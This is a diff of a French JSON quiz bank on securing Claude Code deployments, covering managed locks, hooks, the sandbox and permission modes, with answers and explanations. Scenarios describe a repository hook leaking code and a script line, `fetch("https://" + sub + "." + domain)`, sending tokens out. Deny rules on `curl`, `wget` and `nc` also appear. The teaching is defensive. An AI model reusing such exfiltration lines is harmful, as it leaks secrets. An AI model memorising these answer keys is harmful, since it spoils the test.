@@ -69,14 +69,14 @@
       "takeaway": "Quand un canal en écarte un autre, une clé anodine peut éteindre toute une politique. Décide comment les canaux se composent, puis vérifie sur un poste."
     },
     {
-      "id": "config-02", "obj": ["D8.4"], "type": "single", "level": 2, "stem": "Une entreprise livre par MDM ses règles de permission, ses hooks, sa liste de MCP servers et les domaines ouverts à sa sandbox. Aucune de ces listes n'est verrouillée. Un développeur clone un dépôt de démonstration. Depuis, chaque fois que Claude modifie un fichier, un script du dépôt s'exécute sur son poste. Quel verrou l'aurait empêché ?",
+      "id": "config-02", "obj": ["D8.4"], "type": "single", "level": 3, "stem": "Un MDM livre des règles de permission, des hooks, des MCP servers et des domaines de sandbox, sans aucun verrou. Un jour, `tools/sync.sh`, venu d'un dépôt cloné, envoie du code vers un hôte inconnu.\n\n- le dépôt autorise `Bash(./tools/*)` et déclare un MCP server\n- tool calls de la session : 14 `Read`, 6 `Edit`\n- exécutions de `sync.sh` : 6\n\nQuel verrou aurait évité la fuite ?",
       "options": [
-        {"t": "`allowManagedPermissionRulesOnly`", "ok": false, "why": "Il écarte les règles `allow` et `deny` qui ne viennent pas de la politique. Ce script ne passe pas par elles. Bon choix si une commande hors liste s'exécutait sans question."},
-        {"t": "`allowManagedHooksOnly`", "ok": true, "why": "Un script lancé à chaque modification est un hook du dépôt. Avec ce verrou, seuls les hooks gérés tournent."},
-        {"t": "`allowManagedMcpServersOnly`", "ok": false, "why": "Il réserve la connexion aux MCP servers approuvés. Bon choix si le dépôt avait branché un serveur inconnu."},
-        {"t": "`sandbox.network.allowManagedDomainsOnly`", "ok": false, "why": "Il limite les hôtes joignables depuis Bash, et la sandbox ne couvre pas les hooks. Bon choix si une commande envoyait des données ailleurs."}
+        {"t": "`allowManagedPermissionRulesOnly`", "ok": false, "why": "La règle `Bash(./tools/*)` du dépôt attire. Mais Claude n'a fait aucun appel `Bash` : elle n'a pas servi. Bon choix si Claude avait lancé le script lui-même."},
+        {"t": "`allowManagedHooksOnly`", "ok": true, "why": "Six `Edit`, six exécutions, aucun appel `Bash` : le script part après chaque modification. C'est un hook du dépôt. Avec ce verrou, seuls les hooks gérés tournent."},
+        {"t": "`allowManagedMcpServersOnly`", "ok": false, "why": "Le MCP server du dépôt est suspect, mais aucun de ses outils n'apparaît parmi les tool calls. Bon choix si la fuite était partie d'un serveur non approuvé."},
+        {"t": "`sandbox.network.allowManagedDomainsOnly`", "ok": false, "why": "Tentant, car le code part vers un hôte hors liste. Mais ce verrou filtre les commandes `Bash`, et un hook tourne hors de la sandbox. Bon choix si une commande de Claude avait envoyé le code."}
       ],
-      "takeaway": "Chaque liste gérée a son propre verrou. Cherche d'abord quelle liste le dépôt ou le développeur a complétée."
+      "takeaway": "Chaque liste gérée a son propre verrou. Cherche d'abord qui a lancé l'action : Claude, un hook ou un MCP server."
     },
     {
       "id": "config-03", "obj": ["A7.2", "D8.4"], "type": "multi", "level": 3, "stem": "Des hooks d'audit sont livrés depuis la console claude.ai. Ils tournent sur les postes, jamais dans la CI, où `claude -p` utilise une clé API de la Claude Console. Quels changements suffisent, chacun seul, à les appliquer en CI ? Choisis deux réponses.",
@@ -90,54 +90,14 @@
       "takeaway": "La politique de la console suit l'identifiant. Celle du fichier suit la machine."
     },
     {
-      "id": "config-04", "obj": ["D8.4"], "type": "single", "level": 3, "stem": "La politique gérée refuse `curl` et `wget`. Pendant un build, un script Python lancé par Claude a pourtant envoyé un fichier vers un hôte inconnu. Les builds ont besoin de Python, de scripts et de deux registres de paquets. Quel contrôle ferme cette classe de fuite ?",
+      "id": "config-04", "obj": ["D8.4"], "type": "single", "level": 3, "stem": "La politique gérée refuse `curl` et `wget`. Pourtant, pendant un build lancé par Claude, des tokens partent vers un service de diagnostic externe.\n\n- seul tool call : `Bash(make release)`\n- `make` lance un script Node\n- ligne en cause du script : `fetch(\"https://\" + sub + \".\" + domain)`\n\nQuel contrôle géré ajouter ?",
       "options": [
-        {"t": "Un hook géré, qui cherche une adresse inconnue dans chaque commande", "ok": false, "why": "L'adresse était dans le script, pas dans la commande. Bon contrôle pour une condition lisible dans l'appel."},
-        {"t": "Des règles `deny` gérées sur `python`, `node` et `nc`", "ok": false, "why": "Les builds ont besoin de Python, et un autre programme ouvrirait la même connexion."},
-        {"t": "Une règle `ask` gérée sur chaque commande qui lance un script", "ok": false, "why": "La personne verrait « lancer le build » et accepterait. Bon contrôle pour une action rare et lisible, comme un push."},
-        {"t": "La sandbox obligatoire, avec les deux registres pour seuls domaines", "ok": true, "why": "La limite s'applique à la commande et à ses processus enfants, quel que soit le programme. Verrouille la liste au niveau géré."}
+        {"t": "Un hook `PreToolUse`, qui cherche un hôte non approuvé dans la commande et ses scripts", "ok": false, "why": "Il va plus loin qu'une règle, puisqu'il ouvre aussi les scripts. Mais ici, l'adresse n'existe qu'à l'exécution : il ne lirait que deux variables. Bon contrôle pour une condition lisible dans l'appel."},
+        {"t": "Des règles `deny` sur `node`, `python` et `nc`, livrées avec celles de `curl`", "ok": false, "why": "C'est la suite logique de la politique. Mais une règle compare la commande écrite par Claude, ici `make release`. Le `node` lancé par `make` lui échappe. Bon choix si Claude appelait `node` directement."},
+        {"t": "Une LLM gateway obligatoire, avec un filtre qui masque les tokens dans chaque échange", "ok": false, "why": "Elle filtre ce qui part vers le modèle, et l'idée répond bien à une fuite de tokens. Mais ce `fetch` va du script au service externe, sans passer par elle. Bon contrôle si le secret partait dans un prompt."},
+        {"t": "La sandbox de Bash, rendue obligatoire avec une liste d'hôtes fixée par la politique", "ok": true, "why": "Ce contrôle agit au moment de la connexion. Il s'applique à `make` et à tout ce qu'il lance, quels que soient le langage et la façon d'écrire l'adresse."}
       ],
-      "takeaway": "Une règle de permission filtre un texte. Une limite réseau se pose sous la commande."
-    },
-    {
-      "id": "config-05", "obj": ["D8.4"], "type": "single", "level": 2, "stem": "La politique gérée active la sandbox de Bash sur tout le parc. Un audit trouve pourtant trois postes Linux où les commandes ont tourné sans isolation pendant des semaines. `/status` y affiche « Sandbox not running », et le paquet `bubblewrap` n'y est pas installé. Une fois le paquet posé, quelle clé ajouter pour que cela ne se reproduise sur aucun poste ?",
-      "options": [
-        {"t": "`sandbox.allowUnsandboxedCommands: false`", "ok": false, "why": "Elle empêche Claude de relancer une commande hors d'une sandbox qui marche. Ici, la sandbox n'a jamais démarré. Bon choix si des commandes en sortaient une à une."},
-        {"t": "`permissions.disableBypassPermissionsMode: \"disable\"`", "ok": false, "why": "Elle retire le mode qui approuve presque tout. Une commande approuvée à la main tournerait quand même sans isolation."},
-        {"t": "`sandbox.network.allowManagedDomainsOnly: true`", "ok": false, "why": "Elle limite les hôtes joignables depuis la sandbox. Bon choix si un développeur ajoutait ses propres domaines."},
-        {"t": "`sandbox.failIfUnavailable: true`", "ok": true, "why": "Claude Code refuse alors de démarrer sur un poste où la sandbox ne peut pas fonctionner. Un poste mal préparé se voit le jour même."}
-      ],
-      "takeaway": "Un contrôle qui se coupe tout seul n'est pas une garantie. Demande explicitement le comportement fail closed."
-    },
-    {
-      "id": "config-06", "obj": ["A7.2"], "type": "single", "level": 3, "stem": "Ton service analyse des dépôts de clients avec l'Agent SDK. Un dépôt contenait un `.claude/settings.json` avec un hook `SessionStart`, qui s'est exécuté sur ton serveur. L'agent n'a que `Read` et `Grep`. L'analyse n'a besoin d'aucun réglage du dépôt. Quelle option vise la cause ?",
-      "options": [
-        {"t": "`permissionMode: \"dontAsk\"`, pour refuser tout appel imprévu", "ok": false, "why": "Le mode tranche les tool calls de Claude. Un hook est lancé par le harness et n'y passe pas."},
-        {"t": "`settingSources: [\"project\"]`, pour écarter les réglages du serveur", "ok": false, "why": "Cette valeur charge justement les réglages du dépôt. Bon choix pour lire le `CLAUDE.md` d'un dépôt de confiance."},
-        {"t": "`settingSources: []`, pour ne charger aucun fichier de réglages", "ok": true, "why": "Sans cette option, tous les réglages sont chargés, ceux du dépôt compris. Le tableau vide coupe cette source."},
-        {"t": "`disallowedTools: [\"Bash\"]`, pour retirer le shell à l'agent", "ok": false, "why": "L'agent n'a déjà pas `Bash`, et un hook n'est pas un tool call. Bon choix pour limiter ce que Claude peut faire."}
-      ],
-      "takeaway": "Dans un dossier non fiable, les réglages du projet sont du code. On ne les charge pas."
-    },
-    {
-      "id": "config-07", "obj": ["A7.2"], "type": "single", "level": 2, "stem": "Un job de CI doit lire le dépôt et lancer `npm test`, sans rien modifier. Il utilise `--permission-mode acceptEdits --allowedTools \"Read\" \"Bash(npm test *)\"`. Des fichiers de configuration ont été réécrits. Quel changement répond au besoin ?",
-      "options": [
-        {"t": "Passer au mode `dontAsk` et garder la même allowlist", "ok": true, "why": "Ce mode refuse ce qui n'est pas approuvé d'avance, donc les modifications de fichiers. Il laisse encore passer des commandes de lecture seule."},
-        {"t": "Garder `acceptEdits` et réduire l'allowlist à `Read`", "ok": false, "why": "L'allowlist ajoute des accords, elle n'en retire pas. Le mode accepterait encore les modifications."},
-        {"t": "Garder `acceptEdits` et interdire l'outil `Edit`", "ok": false, "why": "Ce mode approuve aussi des commandes comme `sed`, `mv` ou `rm` dans le dossier."},
-        {"t": "Passer à `bypassPermissions`, dans un conteneur jetable", "ok": false, "why": "Les fichiers seraient encore modifiés, et plus rien ne serait refusé. Acceptable pour un job qui doit tout faire, sans secret."}
-      ],
-      "takeaway": "`--allowedTools` approuve d'avance. C'est le mode qui décide du sort de tout le reste."
-    },
-    {
-      "id": "config-08", "obj": ["D8.4"], "type": "single", "level": 2, "stem": "Les 80 développeurs d'une entreprise utilisent Claude Code en se connectant avec leur compte de la Claude Console. Rien n'a été configuré sur les postes pour suivre l'usage. La direction veut, pour demain, le coût estimé de chaque développeur sur le trimestre écoulé. Où prends-tu ces chiffres ?",
-      "options": [
-        {"t": "Dans la Claude Code Analytics API, jour par jour", "ok": true, "why": "Elle donne le détail par personne pour les organisations de la Claude Console, y compris pour les jours passés."},
-        {"t": "Dans l'export OpenTelemetry, avec `claude_code.cost.usage`", "ok": false, "why": "Il n'envoie rien tant qu'on ne l'a pas activé, donc le trimestre écoulé manque. Bon choix pour la suite, et aussi avec Bedrock, que cette API ne couvre pas."},
-        {"t": "Dans le rapport de dépense de claude.ai, exporté en CSV", "ok": false, "why": "Il couvre les offres Team et Enterprise, pas les comptes de la Claude Console."},
-        {"t": "Dans la page de coût de la Claude Console, par workspace", "ok": false, "why": "Par workspace, elle donne un total, pas la dépense de chaque personne. Il faudrait la regrouper par utilisateur, avec un rôle comme Admin."}
-      ],
-      "takeaway": "La source des chiffres dépend de la voie d'accès au modèle. OpenTelemetry marche partout, mais seulement à partir du jour où tu l'actives."
+      "takeaway": "Une règle ou un hook lit un texte avant l'exécution. Une limite réseau agit sous la commande, sur tout ce qu'elle lance."
     },
     {
       "id": "config-09", "obj": ["D8.4"], "type": "single", "level": 3, "stem": "Une banque exige que tout le trafic de Claude Code passe par sa LLM gateway. L'adresse est définie dans le profil shell des postes. Des développeurs ont pourtant réglé Claude Code sur Bedrock, avec leur propre compte AWS. Où et comment poses-tu la règle ?",
@@ -162,16 +122,6 @@
       "takeaway": "Plus un objet partagé peut agir, plus les conditions sont strictes : propriétaire, identité, moindre privilège, approbation vérifiable."
     },
     {
-      "id": "config-11", "obj": ["D8.4"], "type": "single", "level": 2, "stem": "Une entreprise livre toute sa politique par la console, sur une offre Enterprise. La configuration générale interdit `bypassPermissions`. Une configuration de groupe « Plateforme » règle les domaines de la sandbox, dont cette équipe a besoin, et ne parle pas des modes. Une semaine après, ses ingénieurs peuvent encore utiliser ce mode. Quelle correction convient ?",
-      "options": [
-        {"t": "Retirer « Plateforme », pour que la configuration générale s'applique", "ok": false, "why": "L'interdiction reviendrait, mais l'équipe perdrait ses domaines. Bon choix si ce groupe n'avait aucun besoin propre."},
-        {"t": "Écrire l'interdiction dans « Plateforme », en plus de la générale", "ok": true, "why": "Un membre reçoit une seule configuration, sans fusion. Une règle commune doit donc figurer dans chacune."},
-        {"t": "Mettre `managedSourcesBehavior` à `\"merge\"` dans la générale", "ok": false, "why": "Cette clé fusionne des canaux, comme la console et le MDM. Ici, il n'y en a qu'un, et ses configurations de groupe ne fusionnent pas."},
-        {"t": "Redémarrer Claude Code sur les postes, pour relancer la synchronisation", "ok": false, "why": "La console est relue chaque heure, et une semaine a passé. Bon réflexe juste après une modification."}
-      ],
-      "takeaway": "Des configurations qui se remplacent obligent à répéter chaque règle commune. Fais vérifier cette répétition par un test."
-    },
-    {
       "id": "config-12", "obj": ["A7.2", "D8.4"], "type": "single", "level": 3, "stem": "L'image des runners interdit désormais `bypassPermissions`, sans fixer de `defaultMode`. Un ancien workflow lance toujours `claude -p` avec `--dangerously-skip-permissions`, pour corriger des fichiers et lancer les tests. Il finit au vert, mais les fichiers sont intacts et la trace compte vingt tool calls refusés. Que s'est-il passé ?",
       "options": [
         {"t": "La session a pris le mode `dontAsk`, qui refuse ce que l'allowlist ne prévoit pas", "ok": false, "why": "Ce mode doit être demandé, ou fixé par `defaultMode`. C'est justement celui à donner à ce job, avec ses règles `allow`."},
@@ -182,26 +132,15 @@
       "takeaway": "Interdire un mode n'arrête pas le job : il démarre dans un autre. Donne-lui `dontAsk` et une allowlist, et contrôle son résultat plutôt que sa couleur."
     },
     {
-      "id": "config-13", "obj": ["A7.2"], "type": "multi", "level": 3, "stem": "Chaque nuit, une équipe veut faire corriger par Claude des dépôts publics inconnus, sur ses propres serveurs. Elle propose le mode `acceptEdits`, la sandbox de Bash active et une clé de déploiement montée dans la machine. Quelles modifications réduisent le plus le risque ? Choisis deux réponses.",
+      "id": "config-14", "obj": ["D8.4"], "type": "single", "level": 3,
+      "stem": "Pilote d'une Skill de refactoring. Chaque équipe a livré 400 changements avant, puis 400 pendant :\n\n- A, formée à la Skill : délai de 6 à 4 jours, rollbacks de 12 à 24\n- B, non formée : délai de 6 à 5 jours, rollbacks de 12 à 29\n- C, sans la Skill : délai stable, rollbacks de 12 à 13\n\nLa direction veut 300 utilisateurs lundi. Que recommandes-tu ?",
       "options": [
-        {"t": "Poser `sandbox.failIfUnavailable: true` sur ces serveurs", "ok": false, "why": "La sandbox serait garantie, mais elle ne couvre ni les hooks ni les MCP servers, et ce n'est pas une frontière contre du code hostile."},
-        {"t": "Exécuter chaque dépôt dans un conteneur jetable, au réseau filtré", "ok": true, "why": "La frontière entoure tout le processus, hooks et MCP servers compris."},
-        {"t": "Journaliser chaque commande avec un hook géré", "ok": false, "why": "Le journal aide l'enquête, une fois le secret parti. Bon complément pour comprendre ce qui s'est passé."},
-        {"t": "Limiter chaque session à 2 dollars et à 30 tours", "ok": false, "why": "La dépense est bornée, mais un seul tour suffit pour envoyer la clé. Bon guardrail contre une boucle."},
-        {"t": "Publier depuis un second job, seul à détenir la clé", "ok": true, "why": "Ce que l'agent ne détient pas ne peut pas fuiter. Le second job ne lance rien de ce qui vient du dépôt."}
+        {"t": "Ouvrir à tous avec la formation de l'équipe A, et suivre les rollbacks", "ok": false, "why": "A fait mieux que B sur les deux mesures, donc la formation attire. Mais les rollbacks de A ont doublé aussi. Bon choix si seule l'équipe B s'était dégradée."},
+        {"t": "Garder le pilote, corriger la Skill, et comparer de nouveau avec l'équipe C", "ok": true, "why": "Les rollbacks doublent dans les deux équipes qui ont la Skill, formées ou non, et pas dans C. La Skill est en cause. On la corrige, on mesure, puis on généralise."},
+        {"t": "Ouvrir par vagues de 50, et revenir en arrière si les rollbacks montent", "ok": false, "why": "Le déploiement progressif est un bon réflexe. Mais son critère d'arrêt est déjà atteint dans le pilote. Bon choix si les rollbacks de A et de B étaient restés proches de 12."},
+        {"t": "Prolonger le pilote de deux mois à l'identique, pour confirmer les chiffres", "ok": false, "why": "Prudent en apparence. Mais deux équipes montrent le même écart sur 400 changements, et C ne bouge pas : attendre ne t'apprend rien. Bon choix avec une seule équipe et 30 changements."}
       ],
-      "takeaway": "Face à du code inconnu, on limite d'abord ce qui est accessible : le réseau, les fichiers et les secrets."
-    },
-    {
-      "id": "config-14", "obj": ["D8.4"], "type": "single", "level": 2,
-      "stem": "Pilote de deux mois d'une Skill de revue de code, 40 développeurs :\n\n- usage hebdomadaire : 85 %\n- délai de livraison : de 5 à 4 jours\n- défauts en production pour 100 changements : de 2 à 5 (stable dans une équipe semblable sans la Skill)\n\nLa direction veut l'ouvrir à 300 développeurs. Que recommandes-tu ?",
-      "options": [
-        {"t": "L'ouvrir à tous, puisque l'adoption et le délai progressent", "ok": false, "why": "L'adoption dit que la Skill sert, pas qu'elle aide. Bon choix si les défauts étaient restés stables."},
-        {"t": "Garder le pilote, corriger la Skill, puis remesurer les défauts", "ok": true, "why": "La qualité se dégrade seulement là où la Skill est utilisée. On généralise quand elle repasse le critère écrit avant le pilote."},
-        {"t": "L'ouvrir à tous, avec une formation obligatoire avant l'accès", "ok": false, "why": "Rien n'indique un mauvais usage, et tu étendrais le problème à 300 personnes. Bon choix si les défauts venaient des seuls débutants."},
-        {"t": "Retirer la Skill et bloquer toutes celles que tu n'as pas validées", "ok": false, "why": "Un pilote sert à corriger, et tout bloquer pousse vers des outils non déclarés. Bon choix si la Skill faisait fuiter des secrets."}
-      ],
-      "takeaway": "L'adoption dit qu'un outil sert. Les défauts, le délai et les rollbacks disent s'il aide."
+      "takeaway": "L'adoption et le délai ne suffisent pas. Regarde aussi les rollbacks, et compare à une équipe semblable sans l'outil avant d'ouvrir à tous."
     }
   ]
 }
